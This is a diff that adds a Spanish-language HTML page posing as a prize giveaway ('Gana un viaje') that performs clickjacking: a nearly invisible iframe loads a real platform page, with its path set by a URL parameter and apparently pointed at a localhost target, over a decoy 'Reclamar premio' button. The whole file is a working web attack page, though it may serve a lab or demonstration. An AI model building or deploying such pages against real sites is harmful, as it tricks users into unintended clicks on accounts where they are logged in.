@@ -1,0 +1,9 @@
+<!doctype html><html lang="es"><head><meta charset="utf-8"><title>Gana un viaje</title></head>
+<body><h1>¡Haz clic en el botón para ganar un viaje!</h1>
+<!-- Clickjacking: la plataforma real se carga invisible encima del botón falso -->
+<iframe id="victima" width="700" height="400" style="opacity:0.0001;position:absolute;top:60px;left:0"></iframe>
+<button style="margin-top:120px">Reclamar premio</button>
+<script>
+  const ruta = new URLSearchParams(location.search).get("ruta") || "/panel";
+  document.getElementById("victima").src = "https://localhost:8443" + ruta;
+</script></body></html>
